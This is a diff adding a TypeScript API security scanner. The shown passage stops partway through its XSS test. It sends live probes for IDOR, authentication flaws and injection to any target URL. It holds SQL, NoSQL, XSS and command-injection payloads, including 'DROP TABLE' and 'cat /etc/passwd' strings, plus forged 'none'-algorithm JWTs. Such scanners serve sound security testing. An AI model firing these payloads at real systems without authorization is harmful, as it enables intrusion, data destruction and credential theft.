@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * Production-Ready API Security Scanner
+     3→ * REAL HTTP-Based Security Testing Tool
+     4→ * 
+     5→ * Features:
+     6→ * - IDOR/BOLA (Broken Object Level Authorization) Testing
+     7→ * - Broken Authentication & JWT Security Testing  
+     8→ * - Injection Testing (SQLi, NoSQL, XSS, Command Injection)
+     9→ * - Mass Assignment Vulnerability Detection
+    10→ * - CORS Misconfiguration Testing
+    11→ * - SSL/TLS & Security Header Analysis
+    12→ * - Rate Limiting Detection
+    13→ * - Information Disclosure Detection
+    14→ * 
+    15→ * API Endpoints:
+    16→ * - POST /api/scan          - Full comprehensive security scan
+    17→ * - POST /api/test/idor     - IDOR vulnerability testing only
+    18→ * - POST /api/test/auth     - Authentication bypass testing only
+    19→ * - POST /api/test/injection - Injection vulnerability testing only
+    20→ * - GET  /health            - Health check endpoint
+    21→ */
+    22→
+    23→import { createServer, IncomingMessage, ServerResponse } from 'node:http';
+    24→
+    25→// ============================================================================
+    26→// Type Definitions
+    27→// ============================================================================
+    28→
+    29→interface APIScanResult {
+    30→  vulnerabilityType: string;
+    31→  endpoint: string;
+    32→  method: string;
+    33→  severity: 'critical' | 'high' | 'medium' | 'low';
+    34→  evidence: {
+    35→    requestUrl: string;
+    36→    requestHeaders: Record<string, string>;
+    37→    requestBody?: string;
+    38→    responseStatus: number;
+    39→    responseBody: string;
+    40→    responseTime: number;
+    41→    [key: string]: unknown;
+    42→  };
+    43→  remediation: string;
+    44→  description?: string;
+    45→  owaspCategory?: string;
+    46→  cvssScore?: number;
+    47→}
+    48→
+    49→interface ScanRequest {
+    50→  targetUrl: string;
+    51→  scanTypes?: Array<'idor' | 'auth' | 'injection' | 'mass-assignment' | 'cors' | 'headers' | 'rate-limit' | 'all'>;
+    52→  customHeaders?: Record<string, string>;
+    53→  authToken?: string;
+    54→  endpoints?: string[];
+    55→  maxRequests?: number;
+    56→  rateLimitDelay?: number;
+    57→}
+    58→
+    59→interface ScanResponse {
+    60→  success: boolean;
+    61→  scanId?: string;
+    62→  results?: APIScanResult[];
+    63→  summary?: {
+    64→    totalFindings: number;
+    65→    critical: number;
+    66→    high: number;
+    67→    medium: number;
+    68→    low: number;
+    69→    riskScore: number;
+    70→    duration: number;
+    71→    requestsMade: number;
+    72→  };
+    73→  targetInfo?: TargetInfo;
+    74→  error?: string;
+    75→  timestamp: Date;
+    76→}
+    77→
+    78→interface TargetInfo {
+    79→  url: string;
+    80→  statusCode: number;
+    81→  server?: string;
+    82→  technologies: string[];
+    83→  hasHttps: boolean;
+    84→  corsPolicy?: {
+    85→    allowOrigin?: string;
+    86→    allowCredentials?: string;
+    87→  };
+    88→  securityHeaders: Record<string, boolean>;
+    89→}
+    90→
+    91→// ============================================================================
+    92→// Constants & Payloads
+    93→// ============================================================================
+    94→
+    95→const IDOR_TEST_IDS = [
+    96→  // Sequential IDs
+    97→  '1', '2', '3', '4', '5', '10', '100', '999', '9999',
+    98→  // UUID patterns
+    99→  '00000000-0000-0000-0000-000000000001',
+   100→  '00000000-0000-0000-0000-000000000002',
+   101→  // Edge cases
+   102→  '0', '-1', '-999', '2147483647', '-2147483648',
+   103→  // Special values
+   104→  'null', 'undefined', 'true', 'false',
+   105→  // Admin/user escalation attempts
+   106→  'admin', 'administrator', 'root', 'superuser', 'system',
+   107→  'self', 'current', 'me', 'my', 'default',
+   108→  // Path traversal in ID
+   109→  '../1', '..%2f1', '%2e%2e/1', '..;/1'
+   110→];
+   111→
+   112→const SQL_INJECTION_PAYLOADS = [
+   113→  "' OR '1'='1",
+   114→  '" OR "1"="1',
+   115→  "'; DROP TABLE users; --",
+   116→  "' UNION SELECT NULL--",
+   117→  "1' OR '1'='1' /*",
+   118→  "' UNION SELECT username,password FROM users--",
+   119→  "1; SELECT * FROM users",
+   120→  "' OR 1=1--",
+   121→  "') OR ('1'='1",
+   122→  "' OR ''='",
+   123→  "1' AND '1'='1",
+   124→  "admin'--",
+   125→  "' OR 1=1#",
+   126→  "1' ORDER BY 1--",
+   127→  "1' HAVING 1=1--"
+   128→];
+   129→
+   130→const NOSQL_INJECTION_PAYLOADS = [
+   131→  '{"$gt": ""}',
+   132→  '{"$ne": null}',
+   133→  '{"$where": "true"}',
+   134→  '{"$gt": undefined}',
+   135→  '{"$regex": ".*"}',
+   136→  '{"$in": [true]}',
+   137→  '{"$exists": true}'
+   138→];
+   139→
+   140→const XSS_PAYLOADS = [
+   141→  '<script>alert(1)</script>',
+   142→  '<img src=x onerror=alert(1)>',
+   143→  'javascript:alert(1)',
+   144→  '"<script>alert(1)</script>',
+   145→  '<svg onload=alert(1)>',
+   146→  "'-alert(1)-'",
+   147→  '<img/src=x onerror=alert(1)>',
+   148→  '<body onload=alert(1)>',
+   149→  '{{7*7}}',
+   150→  '${7*7}'
+   151→];
+   152→
+   153→const COMMAND_INJECTION_PAYLOADS = [
+   154→  '; ls',
+   155→  '| ls',
+   156→  '$(ls)',
+   157→  '`ls`',
+   158→  '&& ls',
+   159→  '|| ls',
+   160→  '; cat /etc/passwd',
+   161→  '| cat /etc/passwd',
+   162→  '$(cat /etc/passwd)',
+   163→  '; whoami',
+   164→  '| whoami',
+   165→  '&& whoami'
+   166→];
+   167→
+   168→// eslint-disable-next-line @typescript-eslint/no-explicit-any
+   169→const MASS_ASSIGNMENT_PAYLOADS: Record<string, any>[] = [
+   170→  // Privilege escalation
+   171→  {
+   172→    username: 'testuser',
+   173→    email: 'test@test.com',
+   174→    isAdmin: true,
+   175→    role: 'admin',
+   176→    verified: true,
+   177→    credits: 99999,
+   178→    permission_level: 999
+   179→  },
+   180→  // Role manipulation
+   181→  {
+   182→    email: 'attacker@evil.com',
+   183→    role_id: 1,
+   184→    is_admin: true,
+   185→    is_superuser: true,
+   186→    groups: ['admin']
+   187→  },
+   188→  // Financial manipulation
+   189→  {
+   190→    balance: 999999.99,
+   191→    account_type: 'premium',
+   192→    subscription: 'enterprise'
+   193→  },
+   194→  // Prototype pollution attempt
+   195→  {
+   196→    __proto__: { admin: true },
+   197→    ['constructor']: { prototype: { isAdmin: true } }
+   198→  }
+   199→];
+   200→
+   201→const CORS_TEST_ORIGINS = [
+   202→  'https://evil.com',
+   203→  'https://attacker.com',
+   204→  'null',
+   205→  'https://malicious-site.com',
+   206→  'http://localhost:3000'
+   207→];
+   208→
+   209→const COMMON_ENDPOINTS = [
+   210→  '/api/users',
+   211→  '/api/user',
+   212→  '/api/products',
+   213→  '/api/items',
+   214→  '/api/posts',
+   215→  '/api/orders',
+   216→  '/api/accounts',
+   217→  '/api/profiles',
+   218→  '/users',
+   219→  '/products',
+   220→  '/orders',
+   221→  '/accounts',
+   222→  '/v1/users',
+   223→  '/v1/orders',
+   224→  '/rest/users',
+   225→  '/rest/orders'
+   226→];
+   227→
+   228→// ============================================================================
+   229→// HTTP Request Helper
+   230→// ============================================================================
+   231→
+   232→async function makeHttpRequest(
+   233→  url: string,
+   234→  options: RequestInit & { timeout?: number } = {}
+   235→): Promise<{ response: Response; body: string; responseTimeMs: number }> {
+   236→  const timeout = options.timeout || 10000;
+   237→  const controller = new AbortController();
+   238→  const timeoutId = setTimeout(() => controller.abort(), timeout);
+   239→
+   240→  try {
+   241→    const startTime = Date.now();
+   242→    const response = await fetch(url, {
+   243→      ...options,
+   244→      signal: controller.signal
+   245→    });
+   246→    
+   247→    clearTimeout(timeoutId);
+   248→    const responseTimeMs = Date.now() - startTime;
+   249→
+   250→    let body = '';
+   251→    try {
+   252→      body = await response.text();
+   253→    } catch {
+   254→      body = '';
+   255→    }
+   256→
+   257→    return { response, body, responseTimeMs };
+   258→  } catch (error) {
+   259→    clearTimeout(timeoutId);
+   260→    throw error;
+   261→  }
+   262→}
+   263→
+   264→function generateId(): string {
+   265→  return `scan_${Date.now()}_${Math.random().toString(36).substring(2, 11)}`;
+   266→}
+   267→
+   268→function delay(ms: number): Promise<void> {
+   269→  return new Promise(resolve => setTimeout(resolve, ms));
+   270→}
+   271→
+   272→// ============================================================================
+   273→// IDOR/BOLA Testing Implementation
+   274→// ============================================================================
+   275→
+   276→async function testIDOR(
+   277→  baseUrl: string,
+   278→  endpoint: string,
+   279→  authHeaders: Record<string, string>,
+   280→  maxRequests: number = 50
+   281→): Promise<APIScanResult[]> {
+   282→  const results: APIScanResult[] = [];
+   283→  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+   284→  let requestsMade = 0;
+   285→
+   286→  console.log(`[IDOR Test] Testing endpoint: ${endpoint}`);
+   287→
+   288→  for (const id of IDOR_TEST_IDS) {
+   289→    if (requestsMade >= maxRequests) break;
+   290→
+   291→    const testUrl = `${cleanBaseUrl}${endpoint}/${encodeURIComponent(id)}`;
+   292→    
+   293→    try {
+   294→      const start = Date.now();
+   295→      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+   296→        method: 'GET',
+   297→        headers: authHeaders,
+   298→        timeout: 5000
+   299→      });
+   300→      requestsMade++;
+   301→      const responseTime = Date.now() - start;
+   302→
+   303→      // Check for successful access to potentially unauthorized resource
+   304→      if (response.status === 200 && body.length > 20) {
+   305→        // Heuristics to determine if actual data was returned
+   306→        const isLikelyData = 
+   307→          !body.toLowerCase().includes('not found') &&
+   308→          !body.toLowerCase().includes('unauthorized') &&
+   309→          !body.toLowerCase().includes('forbidden') &&
+   310→          !body.toLowerCase().includes('error') &&
+   311→          !body.toLowerCase().includes('invalid') &&
+   312→          body !== '{}' &&
+   313→          body !== 'null' &&
+   314→          body !== '[]';
+   315→
+   316→        const looksLikeJson = body.trim().startsWith('{') || body.trim().startsWith('[');
+   317→        const hasDataFields = /"id"|"name"|"email"|"username"|"data"|"title"|"\w+Id"/.test(body);
+   318→
+   319→        if (isLikelyData && (looksLikeJson || hasDataFields || body.length > 50)) {
+   320→          const severity: 'critical' | 'high' | 'medium' | 'low' = 
+   321→            ['admin', 'root', 'administrator'].includes(id.toLowerCase()) ? 'critical' :
+   322→            ['0', '-1', '-999'].includes(id) ? 'critical' : 'high';
+   323→
+   324→          results.push({
+   325→            vulnerabilityType: 'idor',
+   326→            endpoint: `${endpoint}/${id}`,
+   327→            method: 'GET',
+   328→            severity,
+   329→            evidence: {
+   330→              requestUrl: testUrl,
+   331→              requestHeaders: authHeaders,
+   332→              responseStatus: response.status,
+   333→              responseBody: body.substring(0, 500),
+   334→              responseTime,
+   335→              testedId: id
+   336→            },
+   337→            description: `Resource accessible with manipulated ID "${id}". This indicates Broken Object Level Authorization (BOLA) allowing access to other users' resources.`,
+   338→            remediation: 'Implement proper authorization checks ensuring users can only access their own resources. Validate ownership at the business logic layer.',
+   339→            owaspCategory: 'API01:2023 - Broken Object Level Authorization',
+   340→            cvssScore: severity === 'critical' ? 8.6 : 7.5
+   341→          });
+   342→        }
+   343→      }
+   344→      
+   345→      // Small delay to avoid overwhelming the server
+   346→      await delay(50);
+   347→    } catch (error) {
+   348→      // Request failed, continue to next test
+   349→      console.log(`[IDOR Test] Request failed for ID ${id}: ${error instanceof Error ? error.message : 'Unknown error'}`);
+   350→    }
+   351→  }
+   352→
+   353→  console.log(`[IDOR Test] Found ${results.length} potential IDOR vulnerabilities`);
+   354→  return results;
+   355→}
+   356→
+   357→// ============================================================================
+   358→// Broken Authentication Testing Implementation
+   359→// ============================================================================
+   360→
+   361→async function testBrokenAuth(
+   362→  baseUrl: string,
+   363→  endpoints: string[],
+   364→  authHeaders: Record<string, string>,
+   365→  maxRequests: number = 30
+   366→): Promise<APIScanResult[]> {
+   367→  const results: APIScanResult[] = [];
+   368→  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+   369→  let requestsMade = 0;
+   370→
+   371→  const testEndpoints = endpoints.length > 0 ? endpoints : COMMON_ENDPOINTS.slice(0, 5);
+   372→
+   373→  console.log(`[Auth Test] Testing ${testEndpoints.length} endpoints`);
+   374→
+   375→  for (const endpoint of testEndpoints) {
+   376→    if (requestsMade >= maxRequests) break;
+   377→
+   378→    const testUrl = `${cleanBaseUrl}${endpoint}`;
+   379→
+   380→    // TEST 1: Access without authentication
+   381→    try {
+   382→      const noAuthHeaders = { ...authHeaders };
+   383→      delete noAuthHeaders['Authorization'];
+   384→      delete noAuthHeaders['authorization'];
+   385→
+   386→      const start = Date.now();
+   387→      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+   388→        method: 'GET',
+   389→        headers: {
+   390→          'User-Agent': 'APISecurityScanner/2.0',
+   391→          'Accept': 'application/json',
+   392→          ...noAuthHeaders
+   393→        },
+   394→        timeout: 5000
+   395→      });
+   396→      requestsMade++;
+   397→      const responseTime = Date.now() - start;
+   398→
+   399→      if (response.status === 200 && body.length > 20) {
+   400→        results.push({
+   401→          vulnerabilityType: 'broken-authentication',
+   402→          endpoint,
+   403→          method: 'GET',
+   404→          severity: 'high',
+   405→          evidence: {
+   406→            requestUrl: testUrl,
+   407→            requestHeaders: { ...noAuthHeaders, Authorization: '[REMOVED]' },
+   408→            responseStatus: response.status,
+   409→            responseBody: body.substring(0, 300),
+   410→            responseTime,
+   411→            authTestType: 'no-auth-required'
+   412→          },
+   413→          description: `Endpoint accessible without authentication: ${endpoint}. Protected resources should require valid credentials.`,
+   414→          remediation: 'Implement proper authentication middleware for all protected endpoints. Use JWT/session validation on every request.',
+   415→          owaspCategory: 'API02:2023 - Broken Authentication',
+   416→          cvssScore: 7.5
+   417→        });
+   418→      }
+   419→
+   420→      await delay(50);
+   421→    } catch (error) {
+   422→      console.log(`[Auth Test] No-auth test failed for ${endpoint}`);
+   423→    }
+   424→
+   425→    if (requestsMade >= maxRequests) break;
+   426→
+   427→    // TEST 2: JWT None Algorithm Attack
+   428→    try {
+   429→      // Create a fake JWT with "none" algorithm
+   430→      const header = btoa(JSON.stringify({ alg: 'none', typ: 'JWT' }));
+   431→      const payload = btoa(JSON.stringify({ 
+   432→        sub: 'admin', 
+   433→        role: 'admin', 
+   434→        isAdmin: true,
+   435→        iat: Math.floor(Date.now() / 1000),
+   436→        exp: Math.floor(Date.now() / 1000) + 3600
+   437→      }));
+   438→      const fakeToken = `${header}.${payload}.`;
+   439→
+   440→      const start = Date.now();
+   441→      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+   442→        method: 'GET',
+   443→        headers: {
+   444→          'User-Agent': 'APISecurityScanner/2.0',
+   445→          'Accept': 'application/json',
+   446→          'Authorization': `Bearer ${fakeToken}`
+   447→        },
+   448→        timeout: 5000
+   449→      });
+   450→      requestsMade++;
+   451→      const responseTime = Date.now() - start;
+   452→
+   453→      if (response.status === 200 && body.length > 20) {
+   454→        results.push({
+   455→          vulnerabilityType: 'jwt-none-algorithm',
+   456→          endpoint,
+   457→          method: 'GET',
+   458→          severity: 'critical',
+   459→          evidence: {
+   460→            requestUrl: testUrl,
+   461→            requestHeaders: { Authorization: `Bearer ${fakeToken.substring(0, 50)}...` },
+   462→            responseStatus: response.status,
+   463→            responseBody: body.substring(0, 300),
+   464→            responseTime,
+   465→            fakeTokenType: 'none-algorithm'
+   466→          },
+   467→          description: 'Server accepts JWT tokens with "none" algorithm, allowing token forgery and privilege escalation.',
+   468→          remediation: 'Explicitly reject "none" algorithm in JWT validation. Use a whitelist of allowed algorithms (HS256, RS256).',
+   469→          owaspCategory: 'API02:2023 - Broken Authentication',
+   470→          cvssScore: 9.8
+   471→        });
+   472→      }
+   473→
+   474→      await delay(50);
+   475→    } catch (error) {
+   476→      console.log(`[Auth Test] JWT none algorithm test failed for ${endpoint}`);
+   477→    }
+   478→
+   479→    if (requestsMade >= maxRequests) break;
+   480→
+   481→    // TEST 3: Algorithm Confusion Attack (RS256 -> HS256)
+   482→    try {
+   483→      // Create a fake token that tries to exploit algorithm confusion
+   484→      const header = btoa(JSON.stringify({ alg: 'HS256', typ: 'JWT' }));
+   485→      const payload = btoa(JSON.stringify({ 
+   486→        sub: 'admin', 
+   487→        role: 'admin', 
+   488→        isAdmin: true,
+   489→        iat: Math.floor(Date.now() / 1000)
+   490→      }));
+   491→      // Sign with a weak/common secret
+   492→      const signature = btoa('secret');
+   493→      const confusedToken = `${header}.${payload}.${signature}`;
+   494→
+   495→      const start = Date.now();
+   496→      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+   497→        method: 'GET',
+   498→        headers: {
+   499→          'User-Agent': 'APISecurityScanner/2.0',
+   500→          'Accept': 'application/json',
+   501→          'Authorization': `Bearer ${confusedToken}`
+   502→        },
+   503→        timeout: 5000
+   504→      });
+   505→      requestsMade++;
+   506→      const responseTime = Date.now() - start;
+   507→
+   508→      if (response.status === 200 && body.length > 20) {
+   509→        results.push({
+   510→          vulnerabilityType: 'jwt-algorithm-confusion',
+   511→          endpoint,
+   512→          method: 'GET',
+   513→          severity: 'critical',
+   514→          evidence: {
+   515→            requestUrl: testUrl,
+   516→            requestHeaders: { Authorization: `Bearer ${confusedToken.substring(0, 50)}...` },
+   517→            responseStatus: response.status,
+   518→            responseBody: body.substring(0, 300),
+   519→            responseTime,
+   520→            attackType: 'algorithm-confusion-RS256-to-HS256'
+   521→          },
+   522→          description: 'Server may be vulnerable to JWT algorithm confusion attack. An attacker can forge tokens by changing the algorithm from RS256 to HS256.',
+   523→          remediation: 'Explicitly verify the expected algorithm for each JWT. Never use the algorithm specified in the token header without validation.',
+   524→          owaspCategory: 'API02:2023 - Broken Authentication',
+   525→          cvssScore: 9.8
+   526→        });
+   527→      }
+   528→
+   529→      await delay(50);
+   530→    } catch (error) {
+   531→      console.log(`[Auth Test] Algorithm confusion test failed for ${endpoint}`);
+   532→    }
+   533→  }
+   534→
+   535→  console.log(`[Auth Test] Found ${results.length} authentication issues`);
+   536→  return results;
+   537→}
+   538→
+   539→// ============================================================================
+   540→// Injection Testing Implementation
+   541→// ============================================================================
+   542→
+   543→async function testInjection(
+   544→  baseUrl: string,
+   545→  endpoints: string[],
+   546→  authHeaders: Record<string, string>,
+   547→  maxRequests: number = 80
+   548→): Promise<APIScanResult[]> {
+   549→  const results: APIScanResult[] = [];
+   550→  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+   551→  let requestsMade = 0;
+   552→
+   553→  const testEndpoints = endpoints.length > 0 ? endpoints : COMMON_ENDPOINTS.slice(0, 3);
+   554→
+   555→  console.log(`[Injection Test] Running SQLi, NoSQL, XSS, Command Injection tests on ${testEndpoints.length} endpoints`);
+   556→
+   557→  for (const endpoint of testEndpoints) {
+   558→    if (requestsMade >= maxRequests) break;
+   559→
+   560→    const baseEndpointUrl = `${cleanBaseUrl}${endpoint}`;
+   561→
+   562→    // ================================================================
+   563→    // SQL Injection Tests
+   564→    // ================================================================
+   565→    console.log(`[Injection Test] Running SQL injection tests on ${endpoint}`);
+   566→    
+   567→    for (const payload of SQL_INJECTION_PAYLOADS.slice(0, 8)) {
+   568→      if (requestsMade >= maxRequests) break;
+   569→
+   570→      // Test via query parameter
+   571→      const injectUrls = [
+   572→        `${baseEndpointUrl}?id=${encodeURIComponent(payload)}`,
+   573→        `${baseEndpointUrl}?search=${encodeURIComponent(payload)}`,
+   574→        `${baseEndpointUrl}?q=${encodeURIComponent(payload)}`,
+   575→        `${baseEndpointUrl}?filter=${encodeURIComponent(payload)}`
+   576→      ];
+   577→
+   578→      for (const injectUrl of injectUrls) {
+   579→        if (requestsMade >= maxRequests) break;
+   580→
+   581→        try {
+   582→          const start = Date.now();
+   583→          const { response, body, responseTimeMs } = await makeHttpRequest(injectUrl, {
+   584→            method: 'GET',
+   585→            headers: {
+   586→              'User-Agent': 'APISecurityScanner/2.0',
+   587→              'Accept': 'application/json, text/html',
+   588→              ...authHeaders
+   589→            },
+   590→            timeout: 8000 // Longer timeout for time-based detection
+   591→          });
+   592→          requestsMade++;
+   593→          const responseTime = Date.now() - start;
+   594→
+   595→          // SQL Error patterns
+   596→          const sqlErrorPatterns = [
+   597→            /sql syntax/i,
+   598→            /mysql/i,
+   599→            /postgresql/i,
+   600→            /oracle/i,
+   601→            /sqlite/i,
+   602→            /unclosed quotation/i,
+   603→            /quoted string/i,
+   604→            /mysql_fetch/i,
+   605→            /ORA-/i,
+   606→            /PLS-/i,
+   607→            /SQLSTATE/,
+   608→            /syntax error.*sql/i,
+   609→            /unexpected token/i,
+   610→            /unrecognized token/i,
+   611→            /warning: mysql/i,
+   612→            /postgresql.*error/i,
+   613→            /microsoft.*odbc/i,
+   614→            /sqlite3.*error/i,
+   615→            /postgres.*error/i
+   616→          ];
+   617→
+   618→          // Check for SQL errors in response
+   619→          for (const pattern of sqlErrorPatterns) {
+   620→            if (pattern.test(body)) {
+   621→              results.push({
+   622→                vulnerabilityType: 'sql-injection',
+   623→                endpoint,
+   624→                method: 'GET',
+   625→                severity: 'critical',
+   626→                evidence: {
+   627→                  requestUrl: injectUrl,
+   628→                  requestHeaders: authHeaders,
+   629→                  responseStatus: response.status,
+   630→                  responseBody: body.substring(0, 500),
+   631→                  responseTime,
+   632→                  payload: payload.substring(0, 100),
+   633→                  errorPattern: pattern.source
+   634→                },
+   635→                description: `SQL injection vulnerability detected. The application returns database errors indicating unsanitized input is being processed.`,
+   636→                remediation: 'Use parameterized queries or prepared statements. Implement input validation and output encoding. Use ORM with proper escaping.',
+   637→                owaspCategory: 'API08:2023 - Security Misconfiguration',
+   638→                cvssScore: 9.8
+   639→              });
+   640→              break;
+   641→            }
+   642→          }
+   643→
+   644→          // Time-based SQLi detection (for SLEEP/BENCHMARK payloads)
+   645→          if ((payload.includes('SLEEP') || payload.includes('sleep') || payload.includes('BENCHMARK')) && responseTimeMs > 4000) {
+   646→            results.push({
+   647→              vulnerabilityType: 'time-based-sql-injection',
+   648→              endpoint,
+   649→              method: 'GET',
+   650→              severity: 'critical',
+   651→              evidence: {
+   652→                requestUrl: injectUrl,
+   653→                requestHeaders: authHeaders,
+   654→                responseStatus: response.status,
+   655→                responseBody: '(time-based detection)',
+   656→                responseTime,
+   657→                payload: payload.substring(0, 100)
+   658→              },
+   659→              description: `Possible time-based SQL injection detected. Response took ${responseTimeMs}ms (threshold: 4000ms), indicating the payload may have executed a SLEEP/delay command.`,
+   660→              remediation: 'Use parameterized queries. Implement query execution timeouts. Validate and sanitize all user input.',
+   661→              owaspCategory: 'API08:2023 - Security Misconfiguration',
+   662→              cvssScore: 8.5
+   663→            });
+   664→          }
+   665→
+   666→          // Boolean-based detection (different responses)
+   667→          if (payload.includes("' OR '1'='1") && response.status === 200 && body.length > 100) {
+   668→            // Compare with normal request
+   669→            try {
+   670→              const { response: normalResp, body: normalBody } = await makeHttpRequest(
+   671→                `${baseEndpointUrl}?id=1`,
+   672→                { method: 'GET', headers: authHeaders, timeout: 5000 }
+   673→              );
+   674→              
+   675→              if (normalResp.status !== response.status || body.length !== normalBody.length) {
+   676→                // Different response might indicate injection worked
+   677→                if (!results.find(r => r.evidence.payload === payload)) {
+   678→                  results.push({
+   679→                    vulnerabilityType: 'boolean-sql-injection',
+   680→                    endpoint,
+   681→                    method: 'GET',
+   682→                    severity: 'high',
+   683→                    evidence: {
+   684→                      requestUrl: injectUrl,
+   685→                      requestHeaders: authHeaders,
+   686→                      responseStatus: response.status,
+   687→                      responseBody: body.substring(0, 400),
+   688→                      responseTime,
+   689→                      payload: payload.substring(0, 100),
+   690→                      normalResponseStatus: normalResp.status,
+   691→                      normalResponseBodyLength: normalBody.length
+   692→                    },
+   693→                    description: 'Possible boolean-based SQL injection. Application responds differently to malicious input compared to normal input.',
+   694→                    remediation: 'Use parameterized queries. Implement consistent error handling that does not reveal SQL state.',
+   695→                    owaspCategory: 'API08:2023 - Security Misconfiguration',
+   696→                    cvssScore: 7.5
+   697→                  });
+   698→                }
+   699→              }
+   700→            } catch {
+   701→              // Normal request failed, continue
+   702→            }
+   703→          }
+   704→
+   705→          await delay(50);
+   706→        } catch (error) {
+   707→          // Request failed
+   708→        }
+   709→      }
+   710→    }
+   711→
+   712→    // ================================================================
+   713→    // NoSQL Injection Tests
+   714→    // ================================================================
+   715→    console.log(`[Injection Test] Running NoSQL injection tests on ${endpoint}`);
+   716→
+   717→    for (const payload of NOSQL_INJECTION_PAYLOADS) {
+   718→      if (requestsMade >= maxRequests) break;
+   719→
+   720→      const injectUrl = `${baseEndpointUrl}?q=${encodeURIComponent(payload)}&search=${encodeURIComponent(payload)}`;
+   721→
+   722→      try {
+   723→        const start = Date.now();
+   724→        const { response, body, responseTimeMs } = await makeHttpRequest(injectUrl, {
+   725→          method: 'GET',
+   726→          headers: {
+   727→            'User-Agent': 'APISecurityScanner/2.0',
+   728→            'Accept': 'application/json',
+   729→            'Content-Type': 'application/json',
+   730→            ...authHeaders
+   731→          },
+   732→          timeout: 5000
+   733→        });
+   734→        requestsMade++;
+   735→        const responseTime = Date.now() - start;
+   736→
+   737→        // NoSQL error indicators
+   738→        const nosqlPatterns = [
+   739→          /mongo/i,
+   740→          /mongodb/i,
+   741→          /bson/i,
+   742→          /\$where/i,
+   743→          /\$ne/i,
+   744→          /\$gt/i,
+   745→          /\$regex/i,
+   746→          /cast to object/i,
+   747→          /query not formatted/i,
+   748→          /syntax error.*json/i
+   749→        ];
+   750→
+   751→        const isNosqlVulnerable = 
+   752→          nosqlPatterns.some(p => p.test(body)) ||
+   753→          (response.status === 200 && body.includes('"data":') && JSON.stringify(payload).length < 20);
+   754→
+   755→        if (isNosqlVulnerable || (response.status === 500 && /mongo|bson/i.test(body))) {
+   756→          results.push({
+   757→            vulnerabilityType: 'nosql-injection',
+   758→            endpoint,
+   759→            method: 'GET',
+   760→            severity: 'high',
+   761→            evidence: {
+   762→              requestUrl: injectUrl,
+   763→              requestHeaders: authHeaders,
+   764→              responseStatus: response.status,
+   765→              responseBody: body.substring(0, 400),
+   766→              responseTime,
+   767→              payload: typeof payload === 'string' ? payload : JSON.stringify(payload)
+   768→            },
+   769→            description: 'NoSQL injection vulnerability detected. MongoDB operators are being processed without proper sanitization.',
+   770→            remediation: 'Use strict schema validation. Allowlist only required query operators. Sanitize all user input before passing to NoSQL queries.',
+   771→            owaspCategory: 'API08:2023 - Security Misconfiguration',
+   772→            cvssScore: 8.0
+   773→          });
+   774→        }
+   775→
+   776→        await delay(50);
+   777→      } catch (error) {
+   778→        // Request failed
+   779→      }
+   780→    }
+   781→
+   782→    // Also test NoSQL injection via POST body
+   783→    for (const payload of NOSQL_INJECTION_PAYLOADS.slice(0, 3)) {
+   784→      if (requestsMade >= maxRequests) break;
+   785→
+   786→      try {
+   787→        const start = Date.now();
+   788→        const { response, body, responseTimeMs } = await makeHttpRequest(baseEndpointUrl, {
+   789→          method: 'POST',
+   790→          headers: {
+   791→            'User-Agent': 'APISecurityScanner/2.0',
+   792→            'Accept': 'application/json',
+   793→            'Content-Type': 'application/json',
+   794→            ...authHeaders
+   795→          },
+   796→          body: JSON.stringify({ username: payload, search: payload }),
+   797→          timeout: 5000
+   798→        });
+   799→        requestsMade++;
+   800→        const responseTime = Date.now() - start;
+   801→
+   802→        if (/mongo|bson|\$ne|\$gt/i.test(body) || response.status === 500) {
+   803→          results.push({
+   804→            vulnerabilityType: 'nosql-injection-post',
+   805→            endpoint,
+   806→            method: 'POST',
+   807→            severity: 'high',
+   808→            evidence: {
+   809→              requestUrl: baseEndpointUrl,
+   810→              requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+   811→              requestBody: JSON.stringify({ username: '[PAYLOAD]', search: '[PAYLOAD]' }),
+   812→              responseStatus: response.status,
+   813→              responseBody: body.substring(0, 400),
+   814→              responseTime,
+   815→              payload: JSON.stringify(payload)
+   816→            },
+   817→            description: 'NoSQL injection via POST body detected. Malicious operators in request body are processed by the database.',
+   818→            remediation: 'Validate and sanitize all input fields. Use schema validation libraries. Reject requests containing MongoDB operators.',
+   819→            owaspCategory: 'API08:2023 - Security Misconfiguration',
+   820→            cvssScore: 8.0
+   821→          });
+   822→        }
+   823→
+   824→        await delay(50);
+   825→      } catch (error) {
+   826→        // Request failed
+   827→      }
+   828→    }
+   829→
+   830→    // ================================================================
+   831→    // XSS (Cross-Site Scripting) Tests
+   832→    // ================================================================
+   833→    console.log(`[Injection Test] Running XSS tests on ${endpoint}`);
+   834→
+   835→    for (const payload of XSS_PAYLOADS.slice(0, 6)) {
+   836→      if (requestsMade >= maxRequests) break;
+   837→
+   838→      const xssUrls = [
+   839→        `${baseEndpointUrl}?q=${encodeURIComponent(payload)}`,
+   840→        `${baseEndpointUrl}?search=${encodeURIComponent(payload)}`,
+   841→        `${baseEndpointUrl}?name=${encodeURIComponent(payload)}`,
+   842→        `${baseEndpointUrl}?input=${encodeURIComponent(payload)}`
+   843→      ];
+   844→
+   845→      for (const xssUrl of xssUrls) {
+   846→        if (requestsMade >= maxRequests) break;
+   847→
+   848→        try {
+   849→          const start = Date.now();
+   850→          const { response, body, responseTimeMs } = await makeHttpRequest(xssUrl, {
+   851→            method: 'GET',
+   852→            headers: {
+   853→              'User-Agent': 'APISecurityScanner/2.0',
+   854→              'Accept': 'text/html,application/json,*/*',
+   855→              ...authHeaders
+   856→            },
+   857→            timeout: 5000
+   858→          });
+   859→          requestsMade++;
+   860→          const responseTime = Date.now() - start;
+   861→
+   862→          // Check if payload is reflected unescaped in response
+   863→          const escapedPayload = payload.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+   864→          
+   865→          // Direct reflection check
+   866→          const isReflected = new RegExp(escapedPayload, 'i').test(body);
+   867→          
+   868→          // Partial reflection checks for common XSS vectors
+   869→          const partialReflection = 
+   870→            body.includes('<script>') ||
+   871→            body.includes('onerror=') ||
+   872→            body.includes('onload=') ||
+   873→            body.includes('javascript:') ||
+   874→            body.includes('alert(');
+   875→
+   876→          if (isReflected || partialReflection) {
+   877→            results.push({
+   878→              vulnerabilityType: 'xss-reflected',
+   879→              endpoint,
